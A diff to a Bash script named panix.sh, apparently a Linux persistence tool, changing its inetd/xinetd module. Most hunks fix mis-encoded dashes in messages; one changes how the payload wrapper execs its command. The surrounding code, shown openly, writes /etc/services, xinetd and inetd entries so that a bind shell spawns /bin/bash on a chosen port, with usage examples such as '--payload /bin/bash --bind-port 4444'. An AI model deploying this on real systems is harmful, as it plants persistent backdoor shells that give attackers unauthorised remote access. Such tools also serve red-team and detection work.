@@ -63,7 +63,7 @@ setup_inetd() {
 				echo "--default (custom bind port):"
 				echo "sudo ./panix.sh --inetd --default --ip 10.10.10.10 --port 1337 --bind-port 8888"
 				echo ""
-				echo "--custom (bind shell ΓÇö spawns /bin/bash per connection):"
+				echo "--custom (bind shell - spawns /bin/bash per connection):"
 				echo "sudo ./panix.sh --inetd --custom --payload /bin/bash --bind-port 4444"
 				exit 0
 				;;
@@ -172,7 +172,7 @@ PAYLOAD_EOF
 		cat > "$payload_script" << PAYLOAD_EOF
 #!/bin/bash
 export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
-exec ${payload}
+exec sh -c $(printf '%q' "$payload")
 PAYLOAD_EOF
 	fi
 
@@ -186,7 +186,7 @@ PAYLOAD_EOF
 		echo "${svc_name}    ${bind_port}/tcp    # PANIX" >> /etc/services
 		echo "[+] Registered ${svc_name} ${bind_port}/tcp in /etc/services"
 	else
-		echo "[*] ${svc_name} already in /etc/services ΓÇö skipping."
+		echo "[*] ${svc_name} already in /etc/services - skipping."
 	fi
 
 	# ================================================================
@@ -200,7 +200,7 @@ PAYLOAD_EOF
 		local xinetd_conf="${xinetd_dir}/panix-svc"
 
 		if [[ -f "$xinetd_conf" ]]; then
-			echo "[!] $xinetd_conf already exists ΓÇö overwriting."
+			echo "[!] $xinetd_conf already exists - overwriting."
 		fi
 
 		cat > "$xinetd_conf" << XINETD_EOF
@@ -253,7 +253,7 @@ XINETD_EOF
 		fi
 
 		if grep -q "PANIX_INETD" "$inetd_conf" 2>/dev/null; then
-			echo "[!] inetd entry already exists ΓÇö skipping."
+			echo "[!] inetd entry already exists - skipping."
 		else
 			cat >> "$inetd_conf" << INETD_EOF
 
